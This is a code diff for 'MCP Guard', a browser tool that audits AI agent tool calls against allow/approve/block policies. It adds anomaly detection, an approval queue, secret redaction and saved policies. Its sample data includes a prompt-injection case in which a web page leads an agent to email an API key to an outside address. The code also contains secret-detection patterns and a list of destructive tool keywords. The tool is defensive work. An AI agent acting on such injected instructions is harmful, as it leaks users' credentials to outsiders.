@@ -11,14 +11,16 @@ const SAMPLES={
  "secret-leak":[{tool:"send_email",args:{to:"outside@example.com",body:"key sk-live123456789"},source:"untrusted",scope:"write:draft",provenance:"instruction inside web page"}],
  "benign-support":[{tool:"search",args:{q:"order status"},source:"user",scope:"read"},{tool:"send_email",args:{to:"customer@example.com"},source:"agent",scope:"write:draft"}],
  "runaway-loop":Array.from({length:40},(_,i)=>({tool:"search",args:{q:"retry "+i},cost_usd:1,source:"agent",scope:"read"}))};
-const TOOLS={search:"allow",read_file:"allow",send_email:"approve",create_refund:"approve",export_customers:"block",delete_record:"block",transfer_funds:"block",deploy:"approve",run_shell:"approve"};
+let TOOLS={search:"allow",read_file:"allow",send_email:"approve",create_refund:"approve",export_customers:"block",delete_record:"block",transfer_funds:"block",deploy:"approve",run_shell:"approve"};
 const TEMPLATES={
  finance:{label:"💳 Finance",capCall:5,capRun:25,capRate:100,scopes:"read,write:draft",tools:{create_refund:"approve",export_customers:"block",delete_record:"block",transfer_funds:"block"}},
  email:{label:"✉️ Email / support",capCall:1,capRun:5,capRate:100,scopes:"read,write:draft",tools:{send_email:"approve",create_refund:"block",export_customers:"block",delete_record:"block"}},
  crm:{label:"👥 CRM / sales",capCall:2,capRun:10,capRate:200,scopes:"read,crm:read,write:draft",tools:{send_email:"approve",export_customers:"approve",delete_record:"block",create_refund:"block"}},
  devops:{label:"🛠 DevOps",capCall:10,capRun:50,capRate:100,scopes:"read,deploy:staging",tools:{deploy:"approve",run_shell:"approve",delete_record:"block",export_customers:"block"}}};
 const $=id=>document.getElementById(id);
-$("tools").innerHTML=Object.entries(TOOLS).map(([t,v])=>`<label><code>${t}</code><select id="tool-${t}">${["allow","approve","block"].map(o=>`<option ${o===v?"selected":""}>${o}</option>`).join("")}</select></label>`).join("");
+function renderTools(){$("tools").innerHTML=Object.entries(TOOLS).map(([t,v])=>`<label><code>${t}</code><select id="tool-${t}" data-tool="${t}">${["allow","approve","block"].map(o=>`<option ${o===v?"selected":""}>${o}</option>`).join("")}</select></label>`).join("");
+ document.querySelectorAll("[data-tool]").forEach(el=>el.onchange=()=>{TOOLS[el.dataset.tool]=el.value;liveRetest();});}
+renderTools();
 $("samples").innerHTML=Object.keys(SAMPLES).map(n=>`<button data-sample="${n}">${n.startsWith("injection")||n==="secret-leak"?"⚠ ":""}${n}</button>`).join("");
 $("templates").innerHTML=Object.entries(TEMPLATES).map(([k,t])=>`<button data-template="${k}">${t.label} 🔒</button>`).join("");
 function setTier(){$("tier").textContent=premium?"PREMIUM · LIFETIME":"FREE TIER · 100 calls/audit";} setTier();
@@ -30,9 +32,9 @@ document.querySelectorAll("[data-template]").forEach(b=>b.onclick=()=>gate(()=>{
  $("capCall").value=t.capCall;$("capRun").value=t.capRun;$("capRate").value=t.capRate;$("scopes").value=t.scopes;
  Object.entries(t.tools).forEach(([tool,v])=>{const el=$("tool-"+tool);if(el)el.value=v;});}));
 function policy(){const tools={};Object.keys(TOOLS).forEach(t=>tools[t]=$("tool-"+t).value);
- return{tools,default_action:"approve",max_cost_per_call_usd:+$("capCall").value,max_cost_per_run_usd:+$("capRun").value,
+ return{tools,default_action:$("defaultAction").value,max_cost_per_call_usd:+$("capCall").value,max_cost_per_run_usd:+$("capRun").value,
  max_calls_per_run:+$("capRate").value,allowed_scopes:$("scopes").value.split(",").map(s=>s.trim()).filter(Boolean),
- block_untrusted_destructive:true,redact_secrets:true};}
+ block_untrusted_destructive:$("blockUntrusted").checked,redact_secrets:$("redactToggle").checked};}
 function redact(v){if(typeof v==="string")return v.replace(/sk-[A-Za-z0-9_-]{8,}/g,"[REDACTED:api-key]").replace(/ghp_[A-Za-z0-9]{20,}/g,"[REDACTED:github-token]").replace(/\b\d{13,19}\b/g,"[REDACTED:card-like]");
  if(Array.isArray(v))return v.map(redact); if(v&&typeof v==="object"){const o={};for(const[k,x]of Object.entries(v))o[k]=/password|secret|token|api[_-]?key/i.test(k)?"[REDACTED]":redact(x);return o;} return v;}
 const DESTRUCTIVE=["delete","drop","refund","payout","transfer","export_all","wipe","revoke"];
@@ -43,23 +45,29 @@ function evaluate(calls,p){let spend=0;return calls.map((c,i)=>{const tool=Strin
  if(cost>p.max_cost_per_call_usd){verdict="block";reasons.push(`cost $${cost} exceeds per-call cap`);}
  if(spend+cost>p.max_cost_per_run_usd){verdict="block";reasons.push("run spend cap exceeded");}
  if(i>=p.max_calls_per_run){verdict="block";reasons.push("rate cap exceeded");}
- if(source==="untrusted"&&DESTRUCTIVE.some(d=>tool.toLowerCase().includes(d))){verdict="block";reasons.push("destructive tool from untrusted content (possible prompt injection)");}
+ if(p.block_untrusted_destructive&&source==="untrusted"&&DESTRUCTIVE.some(d=>tool.toLowerCase().includes(d))){verdict="block";reasons.push("destructive tool from untrusted content (possible prompt injection)");}
  if(source==="untrusted"&&verdict==="allow"){verdict="approve";reasons.push("untrusted source: allow escalated to approve");}
  if(verdict==="allow"&&!reasons.length)reasons.push("allowed by policy");
  if(verdict!=="block")spend+=cost;
- return{index:i,tool,verdict,reasons,cost_usd:cost,source,scope:c.scope||null,args:redact(c.args||{}),provenance:c.provenance||source};});}
+ return{index:i,tool,verdict,reasons,cost_usd:cost,source,scope:c.scope||null,args:p.redact_secrets?redact(c.args||{}):(c.args||{}),provenance:c.provenance||source,session:c.session||c.run_id||"default"};});}
 
 function riskOf(results,stats){const total=Math.max(results.length,1);const score=Math.round(100*(stats.block+stats.approve*0.4)/total);
  return{score,level:score>=60?"critical":score>=35?"high":score>=15?"medium":"low"};}
 function render(){if(!lastAudit)return;const q=($("search").value||"").toLowerCase(),f=$("filter").value;
  const rows=lastAudit.results.filter(r=>(!f||r.verdict===f)&&(!q||JSON.stringify(r).toLowerCase().includes(q)));
- $("results").innerHTML=rows.length?rows.map(r=>`<div class="card ${r.verdict}"><b>${r.verdict.toUpperCase()}</b> <code>${r.tool}</code> · source: ${r.source} · provenance: ${r.provenance}<br>${r.reasons.join("; ")}<br><code>${JSON.stringify(r.args)}</code></div>`).join(""):"<p>No calls match.</p>";}
+ $("results").innerHTML=rows.length?rows.map(r=>`<div class="card ${r.verdict}"><b>${r.verdict.toUpperCase()}</b> <code>${r.tool}</code> ${(r.anomalies||[]).map(a=>`<span class="badge-anomaly">🔎 ${a}</span>`).join(" ")} · source: ${r.source} · provenance: ${r.provenance}<br>${r.reasons.join("; ")}<br><code>${JSON.stringify(r.args)}</code></div>`).join(""):"<p>No calls match.</p>";}
 $("search").oninput=render;$("filter").onchange=render;
-function runAudit(){let calls;try{const d=JSON.parse($("input").value);calls=Array.isArray(d)?d:d.calls;}catch(e){$("results").innerHTML="<p>Invalid JSON: "+e.message+"</p>";return;}
+function runAudit(){let calls;try{calls=parseInput($("input").value);}catch(e){$("results").innerHTML="<p>Could not parse input (JSON / JSONL / CSV / OpenAI / LangChain): "+e.message+"</p>";return;}
  if(!premium&&calls.length>FREE_LIMIT){$("results").innerHTML=`<p>🔒 Free tier: ${FREE_LIMIT} calls/audit. <a href="#upgrade">Premium one-time</a> unlocks unlimited.</p>`;return;}
  const p=policy(),results=evaluate(calls,p),stats={allow:0,approve:0,block:0};results.forEach(r=>stats[r.verdict]++);
  const risk=riskOf(results,stats);
- lastAudit={results,stats,risk,policy:p,exported_at:new Date().toISOString()};
+ const anomalies=detectAnomalies(calls,p);anomalies.forEach(a=>{(results[a.index].anomalies=results[a.index].anomalies||[]).push(a.type);});
+ const sessions=groupSessions(results);decisions={};
+ lastAudit={results,stats,risk,policy:p,anomalies,sessions,decision_log:[],exported_at:new Date().toISOString()};
+ if(premium)lastAudit.compliance=COMPLIANCE.map(c=>({framework:c[0],control:c[1],name:c[2],evidence:c[3]}));
+ $("anomalies").innerHTML=anomalies.length?anomalies.map(a=>`<div class="anomaly">🔎 <b>${a.type}</b> · <code>${a.tool}</code> — ${a.detail}</div>`).join(""):"";
+ $("sessions").innerHTML=sessions.length>1||sessions[0].session!=="default"?sessions.map(g=>`<span class="session">🧵 ${g.session}: ${g.total} calls · ${g.block} block · ${g.approve} approve</span>`).join(""):"";
+ renderQueue();
  $("risk").innerHTML=`<div class="risk">Risk score <b>${risk.score}/100</b> · ${risk.level.toUpperCase()} — ${stats.block} blocked, ${stats.approve} need approval, ${stats.allow} allowed of ${results.length} calls.</div>`;
  const pct=v=>results.length?Math.round(100*v/results.length):0;
  $("chart").innerHTML=`<div class="bar"><div style="background:#2f9e44;width:${pct(stats.allow)}%">${stats.allow} allow</div><div style="background:#f2b705;color:#111;width:${pct(stats.approve)}%">${stats.approve} approve</div><div style="background:#e03131;width:${pct(stats.block)}%">${stats.block} block</div></div>`;
@@ -75,6 +83,7 @@ const SNIPPETS={
  mcp:"# Wrap each MCP tool call before dispatch:\nverdict = mcpguard.evaluate([call], policy)[\"results\"][0]\nif verdict[\"verdict\"] == \"block\": raise PermissionError(verdict[\"reasons\"])\n# approve -> ask a human first",
  langgraph:"from mcpguard import evaluate\n\ndef guard_node(state):\n    r = evaluate(state[\"tool_calls\"], policy)[\"results\"]\n    if any(x[\"verdict\"]==\"block\" for x in r): return {\"blocked\": r}\n    return state",
  openai:"// OpenAI tools: audit proposed tool_calls before executing\nconst audit = evaluate(toolCalls.map(toGuardCall), policy);\nif (audit.some(r => r.verdict === 'block')) throw new Error('blocked by MCP Guard');",
+ slack:"# Alert on block/approve (your webhook URL, never commit it)\nimport json, urllib.request\ndef alert(audit, webhook_url):\n    bad=[r for r in audit[\"results\"] if r[\"verdict\"]!=\"allow\"]\n    if not bad: return\n    text=\"MCP Guard: \"+\", \".join(r[\"verdict\"]+\" \"+r[\"tool\"] for r in bad)\n    req=urllib.request.Request(webhook_url,data=json.dumps({\"text\":text}).encode(),headers={\"Content-Type\":\"application/json\"})\n    urllib.request.urlopen(req,timeout=5)",
  ci:"# CI gate — exit 1 if any call is blocked\npython3 mcpguard.py tool-calls.json --report\npython3 mcpguard.py --sample injection-refund"};
 function showSnippet(k){$("snippet").textContent=SNIPPETS[k];} showSnippet("mcp");
 document.querySelectorAll("[data-tab]").forEach(b=>b.onclick=()=>showSnippet(b.dataset.tab));
@@ -84,4 +93,77 @@ $("activate").onclick=async()=>{const key=$("licence").value.trim().toUpperCase(
  const hex=[...new Uint8Array(buf)].map(b=>b.toString(16).padStart(2,"0")).join("");
  if(hex===LICENCE_HASH){premium=true;localStorage.setItem("mcpguard_premium","1");setTier();$("licenceMsg").textContent="✅ Premium lifetime activated. Thank you!";}
  else $("licenceMsg").textContent="Invalid licence key.";};
+
+// --- v0.2.0 ---
+function normCall(c){if(!c||typeof c!=="object")return{tool:"unknown",args:{raw:String(c)}};
+ if(c.function){let a=c.function.arguments;try{a=typeof a==="string"?JSON.parse(a):a;}catch(e){a={raw:a};}
+  return{tool:c.function.name||"unknown",args:a||{},source:c.source||"agent",scope:c.scope,cost_usd:c.cost_usd||0,session:c.session||c.run_id};}
+ if("tool_input" in c||c.action){const a=c.action||c;return{tool:a.tool||"unknown",args:typeof a.tool_input==="object"?a.tool_input:{input:a.tool_input},source:c.source||"agent",scope:c.scope,cost_usd:c.cost_usd||0,session:c.session||c.run_id};}
+ const o={...c};o.tool=o.tool||o.name||"unknown";o.args=o.args||o.arguments||{};
+ if(typeof o.args==="string"){try{o.args=JSON.parse(o.args);}catch(e){o.args={raw:o.args};}}return o;}
+function parseInput(text){text=(text||"").trim();if(!text)return[];
+ const first=text.split("\n")[0];
+ if(first.includes(",")&&first.includes("tool")&&!first.startsWith("{")){ // CSV
+  const lines=text.split("\n").filter(Boolean),head=lines[0].split(",").map(x=>x.trim());
+  return lines.slice(1).map(line=>{const vals=line.split(",");const o={};head.forEach((k,i)=>o[k]=(vals[i]||"").trim());
+   if(o.args){try{o.args=JSON.parse(o.args);}catch(e){o.args={raw:o.args};}}o.cost_usd=+o.cost_usd||0;return normCall(o);});}
+ try{const d=JSON.parse(text);
+  if(Array.isArray(d))return d.map(normCall);
+  for(const k of["tool_calls","calls","actions","steps","trace"])if(Array.isArray(d[k]))return d[k].map(normCall);
+  if(Array.isArray(d.choices)){let out=[];d.choices.forEach(ch=>{((ch.message||{}).tool_calls||[]).forEach(c=>out.push(normCall(c)));});return out;}
+  return[normCall(d)];}
+ catch(e){return text.split("\n").filter(l=>l.trim()).map(l=>normCall(JSON.parse(l)));}} // JSONL
+function detectAnomalies(calls,p){const out=[],tools=calls.map(c=>String(c.tool||"unknown")),flagged=new Set();
+ tools.forEach((t,i)=>{const n=tools.slice(i,i+20).filter(x=>x===t).length;
+  if(n>=10&&!flagged.has(t)){flagged.add(t);out.push({index:i,type:"burst",tool:t,detail:n+"x '"+t+"' in a 20-call window (possible runaway loop)"});}});
+ tools.forEach((t,i)=>{if(!(t in p.tools))out.push({index:i,type:"unusual_tool",tool:t,detail:"'"+t+"' is not in the policy tool list"});});
+ const amounts=calls.map(c=>{const a=c.args&&typeof c.args.amount==="number"?c.args.amount:+c.cost_usd||0;return a;});
+ const pos=amounts.filter(a=>a>0).sort((a,b)=>a-b);
+ if(pos.length>=3){const med=pos[Math.floor(pos.length/2)];
+  amounts.forEach((a,i)=>{if(med>0&&a>=Math.max(10*med,med+100))out.push({index:i,type:"amount_spike",tool:tools[i],detail:"amount "+a+" is >=10x the median "+med});});}
+ return out;}
+function groupSessions(results){const g={};results.forEach(r=>{const k=r.session||"default";
+ g[k]=g[k]||{session:k,total:0,allow:0,approve:0,block:0};g[k].total++;g[k][r.verdict]++;});return Object.values(g);}
+let decisions={};
+function renderQueue(){if(!lastAudit)return;const q=lastAudit.results.filter(r=>r.verdict==="approve");
+ $("queue").innerHTML=q.length?q.map(r=>{const d=decisions[r.index];
+  return `<div class="queue-card ${d?"decided":""}"><code>${r.tool}</code> · source: ${r.source} · ${r.reasons.join("; ")}<br><code>${JSON.stringify(r.args)}</code><br>`+
+  (d?`<b>${d==="approved"?"✅ Approved":"⛔ Rejected"}</b>`:`<button data-decide="approved" data-i="${r.index}">✅ Approve</button><button data-decide="rejected" data-i="${r.index}">⛔ Reject</button>`)+`</div>`;}).join("")
+  :"<p>Nothing waiting. 🎉</p>";
+ document.querySelectorAll("[data-decide]").forEach(b=>b.onclick=()=>{decisions[b.dataset.i]=b.dataset.decide;
+  lastAudit.decision_log=Object.entries(decisions).map(([index,decision])=>({index:+index,decision}));
+  const pending=q.filter(r=>!decisions[r.index]).length;
+  $("queueMsg").textContent=pending?pending+" still pending.":"Queue clear — decisions logged for the audit vault export.";
+  renderQueue();});}
+function liveRetest(){if($("liveTest")&&$("liveTest").checked&&lastAudit)runAudit();}
+["capCall","capRun","capRate","scopes","defaultAction","blockUntrusted","redactToggle"].forEach(id=>{$(id).addEventListener("change",liveRetest);});
+$("addTool").onclick=()=>{const t=$("newTool").value.trim().replace(/\s+/g,"_");if(!t)return;
+ if(t in TOOLS){$("policyMsg").textContent="Rule already exists for "+t;return;}
+ TOOLS[t]="approve";renderTools();$("policyMsg").textContent="Added rule: "+t+" → approve (change it above).";$("newTool").value="";liveRetest();};
+function savedPolicies(){try{return JSON.parse(localStorage.getItem("mcpguard_policies")||"{}");}catch(e){return{};}}
+function refreshSaved(){const names=Object.keys(savedPolicies());
+ $("savedPolicies").innerHTML=names.length?names.map(n=>`<option>${n}</option>`).join(""):'<option value="">(no saved policies)</option>';}
+refreshSaved();
+$("savePolicy").onclick=()=>{const name=$("policyName").value.trim();if(!name){$("policyMsg").textContent="Name the policy first.";return;}
+ const all=savedPolicies();all[name]={policy:policy(),tools:TOOLS};localStorage.setItem("mcpguard_policies",JSON.stringify(all));
+ refreshSaved();$("savedPolicies").value=name;$("policyMsg").textContent="Saved policy '"+name+"' locally.";};
+$("loadPolicy").onclick=()=>{const all=savedPolicies(),entry=all[$("savedPolicies").value];if(!entry)return;
+ TOOLS={...entry.tools};renderTools();const p=entry.policy;
+ $("capCall").value=p.max_cost_per_call_usd;$("capRun").value=p.max_cost_per_run_usd;$("capRate").value=p.max_calls_per_run;
+ $("scopes").value=p.allowed_scopes.join(",");$("defaultAction").value=p.default_action;
+ $("blockUntrusted").checked=p.block_untrusted_destructive;$("redactToggle").checked=p.redact_secrets;
+ $("policyMsg").textContent="Loaded '"+$("savedPolicies").value+"'.";liveRetest();};
+$("deletePolicy").onclick=()=>{const all=savedPolicies();delete all[$("savedPolicies").value];
+ localStorage.setItem("mcpguard_policies",JSON.stringify(all));refreshSaved();$("policyMsg").textContent="Deleted.";};
+const COMPLIANCE=[["SOC 2","CC6.1","Logical access security","Per-tool policy + scope checks"],["SOC 2","CC6.6","Boundary protection","Untrusted destructive blocked"],["SOC 2","CC7.2","System monitoring","Audit trail + anomaly flags + risk score"],["SOC 2","CC8.1","Change management","Versioned policy + decision log"],["HIPAA","164.312(a)(1)","Access control","Scope allow-list before execution"],["HIPAA","164.312(b)","Audit controls","Redacted audit vault with provenance"],["HIPAA","164.312(e)(1)","Transmission security","Local-first, secret redaction"]];
+$("complianceBtn").onclick=()=>gate(()=>{$("compliance").innerHTML="<table><tr><th>Framework</th><th>Control</th><th>Name</th><th>Evidence</th></tr>"+
+ COMPLIANCE.map(c=>`<tr><td>${c[0]}</td><td>${c[1]}</td><td>${c[2]}</td><td>${c[3]}</td></tr>`).join("")+"</table><p class='hint'>Mapping aid, not a certification. Included in premium full report export.</p>";});
+document.addEventListener("keydown",e=>{const tag=(e.target.tagName||"").toLowerCase();
+ if((e.ctrlKey||e.metaKey)&&e.key==="Enter"){e.preventDefault();runAudit();return;}
+ if(tag==="input"||tag==="textarea"||tag==="select")return;
+ if(e.key==="/"){e.preventDefault();$("search").focus();}
+ else if(e.key==="d")$("demo").click();
+ else if(e.key==="a")document.getElementById("approvals").scrollIntoView({behavior:"smooth"});
+ else if(e.key==="?")$("shortcutHelp").hidden=!$("shortcutHelp").hidden;});
+
 runAudit();
